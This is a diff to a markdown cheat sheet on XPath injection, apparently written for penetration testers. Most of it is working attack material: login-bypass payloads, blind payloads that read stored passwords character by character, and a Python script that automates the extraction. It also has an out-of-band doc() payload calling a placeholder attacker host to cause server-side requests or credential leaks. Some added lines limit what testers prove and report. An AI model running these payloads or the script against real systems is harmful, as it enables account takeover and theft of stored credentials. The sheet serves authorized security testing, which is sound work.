@@ -8,38 +8,39 @@ metadata:
 # XPath Injection
 
 ## Shortcut
-On XML-backed login/search, inject XPath metacharacters to break out of the query. Try `' or '1'='1` and `*` for auth bypass. For data, boolean-blind extract node values char-by-char with `substring()` + `string-length()`. Out-of-band via `doc()` can leak files/NetNTLM.
+On XML-backed login/search, inject XPath metacharacters to break out of the query. Try `' or 1=1 or 'a'='a` for a login. For data, boolean-blind extract node values char-by-char with `substring()` + `string-length()`. `doc()` for callbacks exists only in XPath 2.0 and later.
 
 ## Detection
-- Inject `'` or `' or '1'='1` into the username; a bypassed login or changed result = injectable.
+- `'` gives an error, then `x' or 'a'='a` against `x' or 'a'='b`: different answers, twice, mean your text is part of the query.
 - A malformed-XPath error on `'` hints at injection (then weaponize blind, don't depend on errors).
-- False positives: generic "invalid" for `'`. Confirm with true-vs-false payload response differences.
 
 ## Payloads
 Auth bypass / breakout:
 ```
-' or '1'='1          ' or ''='          x' or 1=1 or 'x'='y
-*                    //*                 x' or name()='username' or 'x'='y
+' or 1=1 or 'a'='a           # user field: every user, mostly the first is taken
+admin' or '1'='2             # user field: exactly admin, whatever the password
+' or '1'='1                  # only in the LAST field (password); in the user field "and" binds first
 ' and count(/*)=1 and '1'='1
 ```
 Blind extraction:
 ```
 ' and string-length(//user[1]/password)=8 and '1'='1       # length
 ' and substring(//user[1]/password,1,1)='a' and '1'='1      # char by char
-substring(//user[userid=5]/username,2,1)=codepoints-to-string(65)
 ```
-OOB (SSRF / NetNTLM leak):
+XPath 1.0 has no comment sign: always end inside an open quote, `... or 'a'='a`.
+
+Only XPath 2.0 and later (Saxon, BaseX, eXist). PHP, Python's lxml, .NET and the JDK have 1.0 and answer "unknown function":
 ```
-' and doc('//attacker/share') and '1'='1
+' and doc('http://YOURS/x') and '1'='1
+' and substring(//user[1]/name,1,1)=codepoints-to-string(97) and '1'='1
 ```
 
 ## Bypasses
-- Quotes filtered -> use `codepoints-to-string()`/`concat()` to build strings without literal quotes.
+- Quotes filtered -> compare two nodes, or use numbers: `string-length(...)=8`; `codepoints-to-string()` in 2.0.
 - `name()`/`count()`/`position()` to enumerate structure when you can't guess node names.
 
 ## Escalation & Impact
 - Auth bypass -> admin login. Blind extraction -> dump the whole XML store (credentials, PII) char-by-char -> ATO.
-- Demonstrate by logging in without creds or extracting one credential node.
 
 ## Blind script
 ```python
@@ -47,10 +48,17 @@ import requests, string
 flag=""
 while True:
   for c in string.printable:
-    r=requests.get(f"http://t?x=admin' and substring(//user/password,{len(flag)+1},1)='{c}")
+    if c in "'": continue
+    r=requests.get("http://t/",params={"x":f"admin' and substring(//user[1]/password,{len(flag)+1},1)='{c}"})
     if "TRUE" in r.text: flag+=c; print(flag); break
   else: break
 ```
+
+## Proof
+- Logged in as your test account without its password, or one field of it read letter by letter. Don't dump the file.
+
+## Do not report
+- An error after `'` and nothing more, or "invalid" for every odd character.
 
 ## Tools
 - [xcat](https://github.com/orf/xcat) (automated XPath extraction), Burp Intruder.
